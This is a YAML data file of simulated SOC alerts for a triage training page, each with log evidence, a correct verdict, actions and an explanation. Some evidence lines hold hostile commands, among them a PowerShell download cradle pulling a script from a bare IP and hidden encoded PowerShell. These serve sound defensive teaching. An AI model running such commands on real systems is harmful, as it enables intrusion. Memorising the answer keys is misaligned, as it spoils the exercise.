@@ -1,0 +1,351 @@
+# Alert triage queue (src/pages/triage.astro). Each alert is what a SOC analyst
+# would see: a detection, the evidence around it, and context. The learner picks
+# a verdict and an action.
+#   verdict: malicious | benign | false-positive
+#     benign = the activity really happened but is authorised or harmless
+#     false-positive = the detection misfired: the activity it claims did not happen
+#   actions: acceptable actions, best first (close | escalate | contain)
+#   tells: the clues that decide it; why: the explanation shown afterwards
+#   notes: titles of related notes (must exist)
+
+- id: db-port-scan
+  title: Inbound scan of database ports
+  source: Suricata
+  severity: medium
+  host: web01 (public web server)
+  context: web01 serves HTTPS only. The firewall in front of it allows 80 and 443 inbound; everything else is dropped after the sensor.
+  evidence: |
+    {"timestamp":"2026-12-18T03:12:41Z","event_type":"alert","src_ip":"45.155.205.17","dest_ip":"203.0.113.10","dest_port":1433,"proto":"TCP","alert":{"signature_id":2010935,"signature":"ET SCAN Suspicious inbound to MSSQL port 1433","severity":2}}
+    {"timestamp":"2026-12-18T03:12:41Z","event_type":"alert","src_ip":"45.155.205.17","dest_ip":"203.0.113.10","dest_port":3306,"proto":"TCP","alert":{"signature_id":2010937,"signature":"ET SCAN Suspicious inbound to mySQL port 3306","severity":2}}
+    {"timestamp":"2026-12-18T03:12:42Z","event_type":"alert","src_ip":"45.155.205.17","dest_ip":"203.0.113.10","dest_port":5432,"proto":"TCP","alert":{"signature_id":2010939,"signature":"ET SCAN Suspicious inbound to PostgreSQL port 5432","severity":2}}
+    zeek conn.log: 45.155.205.17 -> 203.0.113.10 ports 1433,3306,5432  conn_state S0 (SYN, no reply)
+  verdict: benign
+  actions: [close]
+  tells:
+    - "Every connection is S0: the SYN got no answer, so nothing listens and nothing was reached."
+    - Database ports are not exposed on this host at all.
+    - One source sweeping well-known ports is internet background noise that every public IP gets.
+  why: The scan really happened, so it is not a false positive, but it is harmless. Close it, and if this signature fires all day, tune it so that it only alerts when the target answers (a scan that gets a SYN-ACK back is worth a look).
+  notes: [Suricata IDS & Rules, Zeek Network Logs]
+
+- id: checksum-flood
+  title: Hundreds of invalid checksum alerts
+  source: Suricata
+  severity: low
+  host: sensor01 (capture interface eth1)
+  context: The alerts started the day the sensor was moved to a new server. All of them have the sensor's own IP as a source or destination.
+  evidence: |
+    {"event_type":"alert","src_ip":"10.0.5.20","dest_ip":"10.0.5.1","alert":{"signature":"SURICATA TCPv4 invalid checksum","category":"Generic Protocol Command Decode"}}  x459
+    {"event_type":"alert","src_ip":"10.0.5.20","dest_ip":"10.0.0.53","alert":{"signature":"SURICATA UDPv4 invalid checksum","category":"Generic Protocol Command Decode"}}  x286
+    $ ethtool -k eth1 | grep -E 'checksum|offload'
+    rx-checksumming: on
+    tx-checksumming: on
+    generic-receive-offload: on
+  verdict: false-positive
+  actions: [close]
+  tells:
+    - Only traffic to and from the sensor itself is flagged.
+    - Checksum offload is on, so the NIC fills in checksums after the capture point.
+    - It began with a hardware change, not with any change in traffic.
+  why: The packets are fine; the sensor sees them before the network card writes the checksum. Turn offloading off on the capture interface (ethtool -K eth1 rx off tx off gro off) or set checksum-validation to no for that interface, then close. Leaving it means real alerts drown in noise.
+  notes: [Suricata IDS & Rules, Network Visibility & Packet Capture]
+
+- id: rdp-spray-success
+  title: Failed logons followed by a success over RDP
+  source: Windows Security log
+  severity: high
+  host: ts02 (Remote Desktop server, reachable from the internet through a misconfigured NAT rule)
+  context: The account j.novak belongs to an accountant who works 9 to 5 from the office. ts02 should only be reachable over the VPN.
+  evidence: |
+    4625  An account failed to log on   x312 between 02:01 and 02:44
+          Logon Type: 10   Account Name: (administrator, admin, j.novak, scanner, backup, ...)
+          Failure Reason: Unknown user name or bad password   Status: 0xC000006D
+          Source Network Address: 91.92.240.11
+    4624  An account was successfully logged on   02:45:09
+          Logon Type: 10   Account Name: j.novak   Source Network Address: 91.92.240.11
+    4672  Special privileges assigned to new logon   02:45:09   (none: standard user)
+  verdict: malicious
+  actions: [contain, escalate]
+  tells:
+    - "Many account names from one internet address: a password spray, not a user mistyping."
+    - The spray ends with a success for a real user, from the same address, at 02:45.
+    - "Logon type 10 means an interactive RDP session: someone is on the box."
+  why: "An attacker guessed j.novak's password and is logged in. Contain now: kill the session, disable the account, block the address and close the NAT rule. Then escalate as an incident to find what the session did (process creation 4688, Sysmon) and reset the password with phishing-resistant MFA required."
+  notes: [Windows Security Event Logs, Zero Trust & Phishing-Resistant MFA]
+
+- id: stale-password-lockout
+  title: Repeated failed logons for one user
+  source: Windows Security log
+  severity: medium
+  host: dc01
+  context: The helpdesk reset m.horvat's password yesterday afternoon. The user reports being locked out every morning.
+  evidence: |
+    4625  An account failed to log on   x15 between 07:58 and 08:06
+          Logon Type: 3   Account Name: m.horvat
+          Status: 0xC000006D   Sub Status: 0xC000006A (wrong password)
+          Workstation Name: HR-LT-0417   Source Network Address: 10.20.4.117
+    4740  A user account was locked out   08:06
+          Account Name: m.horvat   Caller Computer Name: HR-LT-0417
+    DHCP: 10.20.4.117 leased to HR-LT-0417 (m.horvat's own laptop)
+  verdict: benign
+  actions: [close]
+  tells:
+    - "One account, one source: the user's own laptop on the internal network."
+    - Sub status 0xC000006A is a wrong password for an account that exists.
+    - It started right after a password reset.
+  why: A saved old password (a mapped drive, Outlook, or a stored Windows credential) keeps retrying from the user's own laptop. Close as benign and hand it to the helpdesk to clear Credential Manager. It would be different if the source were a server or an address the user does not use.
+  notes: [Windows Security Event Logs]
+
+- id: kerberoast
+  title: Many service tickets with RC4 from one workstation
+  source: Windows Security log
+  severity: high
+  host: dc01
+  context: The domain enforces AES for users and computers. Service accounts were never reviewed. WS-DEV-031 belongs to a developer.
+  evidence: |
+    4769  A Kerberos service ticket was requested   x27 within 40 seconds, 14:22
+          Account Name: d.kovac@CORP.LOCAL   Client Address: ::ffff:10.20.6.31
+          Service Name: svc_sql, svc_backup, svc_sharepoint, svc_web, ... (27 different)
+          Ticket Encryption Type: 0x17
+          Ticket Options: 0x40810000
+  verdict: malicious
+  actions: [escalate, contain]
+  tells:
+    - Encryption type 0x17 is RC4, which nothing in this domain should still ask for.
+    - 27 different services in 40 seconds is enumeration, not normal use.
+    - The requests come from a user workstation, not from a server that talks to those services.
+  why: This is Kerberoasting. The tickets are encrypted with each service account's password hash and can be cracked offline, so the damage does not need further network activity. Escalate as an incident, isolate WS-DEV-031 if it is compromised, and reset the passwords of all 27 service accounts (long random passwords or gMSAs), then remove RC4 from them.
+  notes: [Kerberos & Kerberos Attacks, AD Attack Paths]
+
+- id: word-spawns-powershell
+  title: Office document starts encoded PowerShell
+  source: Sysmon
+  severity: critical
+  host: FIN-LT-0208
+  context: The user opened an email attachment called Invoice_Dec.docm two minutes before the alert.
+  evidence: |
+    Sysmon Event ID 1  Process Create  09:14:52
+      ParentImage: C:\Program Files\Microsoft Office\root\Office16\WINWORD.EXE
+      Image:       C:\Windows\System32\WindowsPowerShell\v1.0\powershell.exe
+      CommandLine: powershell.exe -nop -w hidden -enc SQBFAFgAIAAoAE4AZQB3AC0ATwBiAGoAZQBjAHQAIABOAGUAdAAuAFcAZQBiAEMAbABpAGUAbgB0ACkA...
+      User: CORP\a.balan
+    Sysmon Event ID 3  Network connection  09:14:53
+      Image: powershell.exe   DestinationIp: 185.225.73.40   DestinationPort: 443
+  verdict: malicious
+  actions: [contain, escalate]
+  tells:
+    - Word has no reason to start PowerShell; this parent and child pair is a classic macro dropper.
+    - -nop -w hidden -enc hides the window and the command (the Base64 decodes to IEX (New-Object Net.WebClient)...).
+    - PowerShell connects out to an unknown address a second later.
+  why: A macro in the attachment ran a downloader. Contain the laptop now (isolate it with EDR), then escalate. Find who else got the email and purge it, and block the destination. The ASR rule "Block Office applications from creating child processes" would have stopped this.
+  notes: [PowerShell & Sysmon Logging, "Defender, ASR & Application Control"]
+
+- id: sccm-encoded
+  title: Encoded PowerShell on every server at 02:00
+  source: Sysmon
+  severity: medium
+  host: 46 servers
+  context: Change CHG-4471 (approved) rolls out a compliance script through Configuration Manager tonight. Last month's run looked the same.
+  evidence: |
+    Sysmon Event ID 1  Process Create  02:00:03 (same minute on 46 servers)
+      ParentImage: C:\Windows\CCM\CcmExec.exe
+      Image:       C:\Windows\System32\WindowsPowerShell\v1.0\powershell.exe
+      CommandLine: powershell.exe -NoProfile -ExecutionPolicy Bypass -EncodedCommand UwBlAHQALQBJAHQAZQBtAFAAcgBvAHAAZQByAHQAeQAgAC0AUABhAHQAaAAgACcASABLAEwATQA6AFwAUwBPAEYAVABXAEEAUgBFAFwAQwBvAHIAcAAnAA==
+      User: NT AUTHORITY\SYSTEM
+    Decoded: Set-ItemProperty -Path 'HKLM:\SOFTWARE\Corp' ...
+    No network connections from these powershell.exe processes.
+  verdict: benign
+  actions: [close]
+  tells:
+    - The parent is the Configuration Manager client, which runs scripts exactly like this.
+    - It matches an approved change, the same time as last month, on every server at once.
+    - Decoding the command shows a registry setting, and there is no outbound traffic.
+  why: Encoded PowerShell is suspicious by itself, so the rule is right to fire, but this is authorised admin activity. Decode it to be sure (always), confirm the change, and close. Consider an exclusion for CcmExec.exe as parent with this script's hash, not for all encoded commands.
+  notes: [PowerShell & Sysmon Logging]
+
+- id: beacon
+  title: Regular small connections to a rare address
+  source: Zeek
+  severity: high
+  host: MKT-LT-0112
+  context: No other host in the company has ever contacted 194.26.29.88. The laptop's owner is on holiday this week; the laptop is on in the office.
+  evidence: |
+    zeek conn.log (excerpt, 1 of 1,402 rows in 24 h)
+    ts            id.orig_h     id.resp_h     id.resp_p  duration  orig_bytes  resp_bytes
+    08:00:01.2    10.20.8.112   194.26.29.88  443        0.41      312         198
+    08:01:02.0    10.20.8.112   194.26.29.88  443        0.39      312         198
+    08:02:01.7    10.20.8.112   194.26.29.88  443        0.44      312         204
+    08:03:02.3    10.20.8.112   194.26.29.88  443        0.40      312         198
+    interval mean 60.4 s, standard deviation 1.1 s
+    zeek ssl.log: server_name (none)  ja4: t13i... (seen on no other host)
+  verdict: malicious
+  actions: [contain, escalate]
+  tells:
+    - A connection every 60 seconds with almost no jitter, all day, while nobody uses the laptop.
+    - "The same tiny request and reply sizes every time: a check-in, not browsing."
+    - A rare destination, no SNI, and a TLS fingerprint unique to this host.
+  why: This is command-and-control beaconing. Isolate the laptop, escalate, and pull its process list and network connections to find the implant. Search all logs for the address and the JA4 fingerprint to see if anything else talks to it.
+  notes: ["Hunting C2, Tunnelling & Exfiltration", Encrypted Traffic Analysis]
+
+- id: dns-tunnel
+  title: Long random DNS names to one domain
+  source: Zeek
+  severity: high
+  host: dev-build03 (Linux build server)
+  context: dev-build03 only needs to reach the internal package mirror and GitHub.
+  evidence: |
+    zeek dns.log (excerpt, 18,744 queries in 2 h, all to the same domain)
+    query                                                                   qtype  rcode
+    a9f3k2l1m0q8w7e6r5t4y3u2i1o0p9.x4b.cdn-sync-check.net                   TXT    NOERROR
+    m2n3b4v5c6x7z8a9s0d1f2g3h4j5k6.x4b.cdn-sync-check.net                   TXT    NOERROR
+    q1w2e3r4t5y6u7i8o9p0a1s2d3f4g5.x4b.cdn-sync-check.net                   TXT    NOERROR
+    domain registered 9 days ago; no A records ever requested for it
+  verdict: malicious
+  actions: [contain, escalate]
+  tells:
+    - "Thousands of unique, high-entropy subdomains under one parent: data is encoded in the names."
+    - TXT queries carry the replies back; normal clients ask for A and AAAA.
+    - A newly registered domain that a build server has no reason to resolve.
+  why: This is DNS tunnelling, used for C2 or exfiltration. Contain the server, block the domain on the resolvers, and escalate. Then find the process making the queries (on Linux, ss -up or auditd) and check what data could have left.
+  notes: ["Hunting C2, Tunnelling & Exfiltration", Zeek Network Logs]
+
+- id: backup-upload
+  title: 380 GB uploaded to cloud storage overnight
+  source: Zeek
+  severity: high
+  host: fs01 (file server)
+  context: The backup job on fs01 sends an encrypted copy to the company's backup bucket every night at 01:00. The CMDB lists the bucket endpoint. Last week's nightly totals were between 350 and 400 GB.
+  evidence: |
+    zeek conn.log
+    ts        id.orig_h   id.resp_h      id.resp_p  duration  orig_bytes
+    01:00:04  10.0.2.15   s3.eu-central-003.backblazeb2.com (149.137.136.20)  443  12,880 s  408,021,334,016
+    zeek ssl.log: server_name s3.eu-central-003.backblazeb2.com, certificate valid
+    process on fs01 (from EDR): Veeam.Agent.exe, scheduled task VeeamNightly
+  verdict: benign
+  actions: [close]
+  tells:
+    - The destination is the documented backup endpoint, with a valid certificate for that name.
+    - The time and the size match the nightly job and last week's history.
+    - The process is the backup agent started by its scheduled task.
+  why: Large uploads are the right thing to alert on, and this one is explained by every piece of context. Close it. Volume rules work better with a baseline per host, so that a 380 GB upload from fs01 at 01:00 is normal but one from a laptop is not.
+  notes: ["Hunting C2, Tunnelling & Exfiltration"]
+
+- id: ssh-background
+  title: Thousands of failed SSH logins on the bastion
+  source: Linux auth.log
+  severity: medium
+  host: bastion01
+  context: bastion01 allows only key authentication (PasswordAuthentication no), and root login is disabled.
+  evidence: |
+    Dec 18 04:10:11 bastion01 sshd[88213]: Invalid user admin from 218.92.0.112 port 51522
+    Dec 18 04:10:11 bastion01 sshd[88213]: Connection closed by invalid user admin 218.92.0.112 port 51522 [preauth]
+    Dec 18 04:10:13 bastion01 sshd[88215]: Invalid user ubuntu from 218.92.0.112 port 52311
+    Dec 18 04:10:13 bastion01 sshd[88215]: Connection closed by invalid user ubuntu 218.92.0.112 port 52311 [preauth]
+    $ grep -c 'Accepted' /var/log/auth.log    ->  14  (all publickey, all known admin keys and office IPs)
+  verdict: benign
+  actions: [close]
+  tells:
+    - "Every attempt ends [preauth]: no password can work because passwords are off."
+    - The user names are generic guesses (admin, ubuntu), not real accounts.
+    - Every successful login is a known key from a known address.
+  why: Any SSH port on the internet gets this all day. It is real, and harmless while key-only auth holds. Close it, and make sure fail2ban or a rate limit keeps the log readable. The alert worth having is an Accepted line from an unknown key or address.
+  notes: [Authentication Logs]
+
+- id: ssh-root-compromise
+  title: Root login by password, then a new user
+  source: Linux auth.log
+  severity: critical
+  host: legacy-app02 (CentOS, internet-facing)
+  context: legacy-app02 was set up years ago and still allows password logins for root.
+  evidence: |
+    Dec 18 03:41:52 legacy-app02 sshd[3120]: Failed password for root from 103.149.28.31 port 40112 ssh2   (x842 since 03:02)
+    Dec 18 03:42:07 legacy-app02 sshd[3188]: Accepted password for root from 103.149.28.31 port 40598 ssh2
+    Dec 18 03:42:31 legacy-app02 useradd[3215]: new user: name=sysupdate, UID=0, GID=0, home=/home/sysupdate, shell=/bin/bash
+    Dec 18 03:43:02 legacy-app02 crontab[3240]: (root) REPLACE (root)
+  verdict: malicious
+  actions: [contain, escalate]
+  tells:
+    - A long run of failed root passwords from one address ends in Accepted.
+    - "Within a minute a second account with UID 0 appears: a backdoor root user."
+    - "Root's crontab is replaced right after: persistence."
+  why: "The server was brute-forced and the attacker has root with two ways back in. Contain: cut it off the network (keep it running for memory and disk evidence), then escalate. Do not just delete the user; treat the host as untrusted and rebuild it, with keys only and root login disabled."
+  notes: [Authentication Logs, Attack Lifecycle & MITRE ATT&CK]
+
+- id: aitm-signin
+  title: Sign-in from a new country right after a phishing click
+  source: Entra ID sign-in logs
+  severity: high
+  host: user l.popescu
+  context: Ten minutes earlier the user clicked a link in an email saying a shared document was waiting. The company uses push notifications for MFA.
+  evidence: |
+    09:31  l.popescu  Success  Bucharest, RO  Windows 11 / Edge  MFA: push approved  (usual device)
+    09:33  l.popescu  Success  Frankfurt, DE  IP 45.144.31.9 (hosting provider)  Linux / Chrome
+           Authentication requirement: Multifactor   MFA detail: satisfied by claim in the token
+    09:35  New inbox rule "  " : move messages containing "invoice", "payment" to RSS Subscriptions
+    proxy log 09:31  l.popescu -> https://login.micros0ft-docs.com/common/oauth2/...
+  verdict: malicious
+  actions: [contain, escalate]
+  tells:
+    - The user's MFA push was approved on a lookalike domain (micros0ft) a minute before.
+    - "The second sign-in reuses the MFA claim from a hosting provider: a stolen session token."
+    - A hidden inbox rule that buries payment emails is the start of invoice fraud.
+  why: "An adversary-in-the-middle phishing kit relayed the login and stole the session cookie, so MFA did not help. Contain: revoke all sessions and refresh tokens, reset the password, remove the inbox rule, block the domain. Escalate to check what was read or sent. The fix for the future is phishing-resistant MFA (passkeys or FIDO2), which will not sign in to the wrong domain."
+  notes: [AI-Powered Phishing & Account Takeover, Zero Trust & Phishing-Resistant MFA, Entra ID & Hybrid Identity]
+
+- id: impossible-travel-vpn
+  title: Impossible travel between two cities
+  source: Entra ID sign-in logs
+  severity: medium
+  host: user t.ionescu
+  context: The company's VPN gateway is in Amsterdam, and all traffic from VPN users leaves from its address 198.51.100.7.
+  evidence: |
+    10:02  t.ionescu  Success  Cluj-Napoca, RO  IP 86.120.44.10 (home ISP)  Windows 11 / Edge  compliant device  MFA: passkey
+    10:21  t.ionescu  Success  Amsterdam, NL    IP 198.51.100.7             Windows 11 / Edge  compliant device  same device ID
+  verdict: false-positive
+  actions: [close]
+  tells:
+    - The second address is the company's own VPN gateway.
+    - The device ID is the same, and it is a compliant, managed device.
+    - The user connected to the VPN between the two sign-ins; nobody actually travelled.
+  why: "The travel the rule claims never happened: the user turned the VPN on. Close it and add the VPN egress range as a known location so this rule stops firing for it."
+  notes: [Entra ID & Hybrid Identity, Zero Trust & Phishing-Resistant MFA]
+
+- id: new-admin-account
+  title: New account added to Domain Admins at night
+  source: Windows Security log
+  severity: high
+  host: dc02
+  context: There is no change ticket. The helpdesk account helpdesk.k works day shifts and is not normally allowed to change Domain Admins.
+  evidence: |
+    4720  A user account was created              03:10:44  Subject: helpdesk.k  New Account: svc_update2
+    4728  A member was added to a security-enabled global group   03:11:02
+          Subject: helpdesk.k   Member: svc_update2   Group: Domain Admins
+    4624  Logon Type 3  Account: helpdesk.k  Source Network Address: 10.20.9.44 (not helpdesk.k's PC)
+  verdict: malicious
+  actions: [escalate, contain]
+  tells:
+    - A new account goes straight into Domain Admins with no change ticket.
+    - It happens at 03:10 from an account that works days, from a machine that is not theirs.
+    - The name imitates a service account to blend in.
+  why: Treat this as privilege escalation and persistence until proven otherwise. Escalate at once (a domain admin compromise is a major incident), disable svc_update2 and helpdesk.k, and investigate 10.20.9.44. Even if it turns out to be a rogue admin shortcut, it broke change control and must be reversed.
+  notes: [Securing Active Directory, Windows Security Event Logs]
+
+- id: cradle-scriptblock
+  title: PowerShell download cradle in script block log
+  source: PowerShell log
+  severity: high
+  host: SRV-APP-07
+  context: SRV-APP-07 runs an internal web application. No one has a reason to run interactive PowerShell on it.
+  evidence: |
+    Microsoft-Windows-PowerShell/Operational  Event ID 4104  Creating Scriptblock text (1 of 1)
+      IEX (New-Object Net.WebClient).DownloadString('http://198.18.7.23/a.ps1')
+      ScriptBlock ID: 6f1d...   Path: (none)
+    Sysmon Event ID 1: ParentImage w3wp.exe -> cmd.exe -> powershell.exe   User: IIS APPPOOL\AppPool01
+  verdict: malicious
+  actions: [contain, escalate]
+  tells:
+    - IEX plus DownloadString fetches a script and runs it in memory without writing a file.
+    - "The chain starts at w3wp.exe, the IIS worker: the web application was exploited to run commands."
+    - Plain http to a bare IP address, from a server that never runs PowerShell.
+  why: Someone exploited the web app and is pulling a second stage. Contain the server and escalate. Script block logging captured the real command even though it was never saved to disk, which is exactly why it is turned on.
+  notes: [PowerShell & Sysmon Logging, Attack Lifecycle & MITRE ATT&CK]
